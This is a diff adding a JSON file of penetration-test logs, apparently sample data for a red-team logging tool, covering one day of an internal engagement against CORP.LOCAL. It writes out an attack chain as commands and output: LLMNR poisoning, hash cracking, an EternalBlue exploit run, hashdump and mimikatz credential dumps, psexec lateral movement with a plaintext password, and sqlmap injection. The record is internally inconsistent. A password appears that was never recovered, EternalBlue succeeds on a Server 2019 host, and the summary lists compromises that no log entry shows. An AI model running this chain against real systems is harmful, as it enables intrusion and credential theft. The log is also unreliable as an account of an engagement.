@@ -1,0 +1,284 @@
+{
+  "operation": {
+    "name": "Corp Pentest Q1 2024",
+    "startDate": "2024-01-15T09:00:00Z",
+    "endDate": "2024-01-16T17:00:00Z",
+    "client": "CORP.LOCAL",
+    "scope": "10.0.0.0/24",
+    "type": "Internal Penetration Test"
+  },
+  "logs": [
+    {
+      "id": "log-001",
+      "timestamp": "2024-01-15T09:15:00Z",
+      "hostname": "ATTACKER",
+      "username": "root",
+      "command": "whoami",
+      "output": "root",
+      "tags": [
+        "recon",
+        "initial-access"
+      ],
+      "operator": "analyst1"
+    },
+    {
+      "id": "log-002",
+      "timestamp": "2024-01-15T09:16:00Z",
+      "hostname": "ATTACKER",
+      "username": "root",
+      "command": "ifconfig eth0",
+      "output": "eth0: inet 10.0.0.100 netmask 255.255.255.0",
+      "tags": [
+        "recon",
+        "network"
+      ],
+      "operator": "analyst1"
+    },
+    {
+      "id": "log-003",
+      "timestamp": "2024-01-15T09:20:00Z",
+      "hostname": "ATTACKER",
+      "username": "root",
+      "command": "nmap -sn 10.0.0.0/24",
+      "output": "Host 10.0.0.5 is up (0.001s latency).\nHost 10.0.0.10 is up (0.002s latency).\nHost 10.0.0.15 is up (0.001s latency).\nHost 10.0.0.20 is up (0.003s latency).\nHost 10.0.0.25 is up (0.002s latency).\n5 hosts up.",
+      "tags": [
+        "recon",
+        "scanning",
+        "network-discovery"
+      ],
+      "operator": "analyst1"
+    },
+    {
+      "id": "log-004",
+      "timestamp": "2024-01-15T09:30:00Z",
+      "hostname": "ATTACKER",
+      "username": "root",
+      "command": "nmap -sV -sC -p- 10.0.0.5",
+      "output": "PORT     STATE SERVICE     VERSION\n22/tcp   open  ssh         OpenSSH 7.4\n88/tcp   open  kerberos    Microsoft Windows Kerberos\n135/tcp  open  msrpc       Microsoft Windows RPC\n389/tcp  open  ldap        Microsoft Windows AD LDAP\n445/tcp  open  microsoft-ds Windows Server 2019 SMB\n3389/tcp open  ms-wbt-server",
+      "tags": [
+        "recon",
+        "scanning",
+        "port-scan"
+      ],
+      "operator": "analyst1"
+    },
+    {
+      "id": "log-005",
+      "timestamp": "2024-01-15T09:45:00Z",
+      "hostname": "ATTACKER",
+      "username": "root",
+      "command": "nmap -sV -sC -p- 10.0.0.15",
+      "output": "PORT     STATE SERVICE VERSION\n22/tcp   open  ssh     OpenSSH 8.2p1\n80/tcp   open  http    Apache httpd 2.4.41\n443/tcp  open  ssl/http Apache httpd 2.4.41\n8080/tcp open  http    Apache Tomcat 9.0.31",
+      "tags": [
+        "recon",
+        "scanning",
+        "port-scan"
+      ],
+      "operator": "analyst2"
+    },
+    {
+      "id": "log-006",
+      "timestamp": "2024-01-15T10:00:00Z",
+      "hostname": "ATTACKER",
+      "username": "root",
+      "command": "responder -I eth0 -wrf",
+      "output": "[+] Listening for events...\n[*] [LLMNR] Poisoned answer sent to 10.0.0.25\n[HTTP] NTLMv2 hash captured for CORP\\jsmith",
+      "tags": [
+        "credential-access",
+        "llmnr-poisoning"
+      ],
+      "operator": "analyst1"
+    },
+    {
+      "id": "log-007",
+      "timestamp": "2024-01-15T10:15:00Z",
+      "hostname": "ATTACKER",
+      "username": "root",
+      "command": "hashcat -m 5600 captured_hashes.txt /usr/share/wordlists/rockyou.txt",
+      "output": "jsmith::CORP:...:Welcome1!\nsvc_backup::CORP:...:Backup2024!\n\nSession completed. 2 passwords recovered.",
+      "tags": [
+        "credential-access",
+        "password-cracking"
+      ],
+      "operator": "analyst1"
+    },
+    {
+      "id": "log-008",
+      "timestamp": "2024-01-15T10:30:00Z",
+      "hostname": "ATTACKER",
+      "username": "root",
+      "command": "crackmapexec smb 10.0.0.5 -u admin -p 'P@ssw0rd2024!'",
+      "output": "SMB  10.0.0.5  445  DC01  [+] CORP.LOCAL\\admin:P@ssw0rd2024! (Pwn3d!)",
+      "tags": [
+        "credential-access",
+        "smb",
+        "valid-credentials"
+      ],
+      "operator": "analyst2"
+    },
+    {
+      "id": "log-009",
+      "timestamp": "2024-01-15T10:32:00Z",
+      "hostname": "ATTACKER",
+      "username": "root",
+      "command": "python3 ms17_010_eternalblue.py 10.0.0.5",
+      "output": "[+] Connection established\n[+] Target is VULNERABLE\n[*] Sending exploit payload...\n[+] Exploit completed! Meterpreter session opened.",
+      "tags": [
+        "exploitation",
+        "ms17-010",
+        "eternalblue"
+      ],
+      "operator": "analyst1"
+    },
+    {
+      "id": "log-010",
+      "timestamp": "2024-01-15T10:33:00Z",
+      "hostname": "DC01",
+      "username": "SYSTEM",
+      "command": "whoami",
+      "output": "nt authority\\system",
+      "tags": [
+        "post-exploitation",
+        "privilege-escalation"
+      ],
+      "operator": "analyst1"
+    },
+    {
+      "id": "log-011",
+      "timestamp": "2024-01-15T10:35:00Z",
+      "hostname": "DC01",
+      "username": "SYSTEM",
+      "command": "net user /domain",
+      "output": "User accounts for \\\\DC01.CORP.LOCAL\n---\nAdministrator  Guest  krbtgt  jsmith  svc_sql  svc_backup  helpdesk  admin",
+      "tags": [
+        "post-exploitation",
+        "enumeration",
+        "domain-users"
+      ],
+      "operator": "analyst1"
+    },
+    {
+      "id": "log-012",
+      "timestamp": "2024-01-15T10:36:00Z",
+      "hostname": "DC01",
+      "username": "SYSTEM",
+      "command": "hashdump",
+      "output": "Administrator:500:aad3b435b51404ee:e02bc503339d51f71d913c245d35b50b:::\nkrbtgt:502:aad3b435b51404ee:b889e0d47d6fe22c8f0463a717f460dc:::\njsmith:1104:aad3b435b51404ee:c5a237b7e9d8e708d8436b6148a25fa1:::\nsvc_sql:1103:aad3b435b51404ee:7c3d2e8ecb34ae88b3f593b1a73fbfe1:::",
+      "tags": [
+        "credential-access",
+        "hashdump",
+        "ntlm"
+      ],
+      "operator": "analyst1"
+    },
+    {
+      "id": "log-013",
+      "timestamp": "2024-01-15T10:40:00Z",
+      "hostname": "DC01",
+      "username": "SYSTEM",
+      "command": "mimikatz sekurlsa::logonpasswords",
+      "output": "Authentication Id : 0 ; 996\nUser Name : svc_sql\nDomain : CORP\n * NTLM : 7c3d2e8ecb34ae88b3f593b1a73fbfe1\n * SHA1 : a4f49c406510bdcab6824ee7c30fd852e32329de",
+      "tags": [
+        "credential-access",
+        "mimikatz",
+        "credential-dumping"
+      ],
+      "operator": "analyst1"
+    },
+    {
+      "id": "log-014",
+      "timestamp": "2024-01-15T11:00:00Z",
+      "hostname": "ATTACKER",
+      "username": "root",
+      "command": "psexec.py CORP/admin:P@ssw0rd2024!@10.0.0.10",
+      "output": "[*] Requesting shares on 10.0.0.10...\n[*] Found writable share ADMIN$\n[*] Uploading file...\n[*] Opening SVCManager on 10.0.0.10...\n[*] Creating service...\n[*] Starting service...\nMicrosoft Windows [Version 10.0.17763.1]\n(c) 2018 Microsoft Corporation.\nC:\\Windows\\system32>",
+      "tags": [
+        "lateral-movement",
+        "psexec",
+        "smb"
+      ],
+      "operator": "analyst2"
+    },
+    {
+      "id": "log-015",
+      "timestamp": "2024-01-15T11:05:00Z",
+      "hostname": "SQLDB01",
+      "username": "SYSTEM",
+      "command": "whoami",
+      "output": "nt authority\\system",
+      "tags": [
+        "post-exploitation",
+        "lateral-movement"
+      ],
+      "operator": "analyst2"
+    },
+    {
+      "id": "log-016",
+      "timestamp": "2024-01-15T11:10:00Z",
+      "hostname": "SQLDB01",
+      "username": "SYSTEM",
+      "command": "sqlcmd -S localhost -Q \"SELECT name FROM sys.databases\"",
+      "output": "name\n----\nmaster\nmsdb\nmodel\ntempdb\nwebapp_production\nhr_data\nfinance_2024",
+      "tags": [
+        "post-exploitation",
+        "data-access",
+        "database"
+      ],
+      "operator": "analyst2"
+    },
+    {
+      "id": "log-017",
+      "timestamp": "2024-01-15T11:30:00Z",
+      "hostname": "ATTACKER",
+      "username": "root",
+      "command": "psexec.py CORP/admin:P@ssw0rd2024!@10.0.0.20",
+      "output": "[*] Requesting shares on 10.0.0.20...\n[*] Found writable share ADMIN$\n[*] Creating service...\n[*] Starting service...\nC:\\Windows\\system32>",
+      "tags": [
+        "lateral-movement",
+        "psexec"
+      ],
+      "operator": "analyst1"
+    },
+    {
+      "id": "log-018",
+      "timestamp": "2024-01-15T11:35:00Z",
+      "hostname": "FILESVR01",
+      "username": "SYSTEM",
+      "command": "dir C:\\SharedDocs",
+      "output": "Directory of C:\\SharedDocs\n01/10/2024  passwords.xlsx\n01/12/2024  network_diagram.vsd\n01/14/2024  IT_procedures.docx\n01/15/2024  employee_list.csv",
+      "tags": [
+        "post-exploitation",
+        "data-access",
+        "sensitive-files"
+      ],
+      "operator": "analyst1"
+    },
+    {
+      "id": "log-019",
+      "timestamp": "2024-01-15T12:00:00Z",
+      "hostname": "ATTACKER",
+      "username": "root",
+      "command": "sqlmap -u 'http://10.0.0.15/page?id=1' --dbs",
+      "output": "[INFO] GET parameter 'id' is injectable\navailable databases [4]:\n[*] information_schema\n[*] mysql\n[*] performance_schema\n[*] webapp_production",
+      "tags": [
+        "exploitation",
+        "sqli",
+        "web-app"
+      ],
+      "operator": "analyst2"
+    },
+    {
+      "id": "log-020",
+      "timestamp": "2024-01-15T12:30:00Z",
+      "hostname": "ATTACKER",
+      "username": "root",
+      "command": "echo 'Engagement Day 1 Complete - Notes'",
+      "output": "Engagement summary:\n- 5 hosts compromised (DC01, SQLDB01, WEBSVR01, FILESVR01, WS-PC042)\n- Domain Admin obtained via MS17-010 on DC01\n- Lateral movement via PsExec to SQLDB01 and FILESVR01\n- SQL injection found on WEBSVR01\n- Multiple credential sets recovered\n- Sensitive files identified on FILESVR01",
+      "tags": [
+        "notes",
+        "summary"
+      ],
+      "operator": "analyst1"
+    }
+  ]
+}
